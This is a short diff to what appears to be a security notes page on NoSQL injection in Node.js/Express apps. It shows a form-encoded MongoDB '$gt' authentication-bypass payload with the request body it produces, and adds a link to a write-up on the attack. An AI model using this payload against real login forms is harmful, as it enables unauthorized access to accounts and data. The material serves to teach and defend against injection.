@@ -24,4 +24,5 @@
 Content-Type: `application/x-www-form-urlencoded`  <br>
 username[$gt]=&password[$gt]= <br><br>
 **you will get:**<br><br>
-`request.body = {username: {'$gt': ''}, password: {"$gt": ""}};`
+`request.body = {username: {'$gt': ''}, password: {"$gt": ""}};` <br> <br>
+[mongodb_injection_nodejs.txt](https://gist.github.com/mchow01/49f8979829f1c488d922) : MongoDB Request Injection Attack in Node.js + Express Web Applications <br>
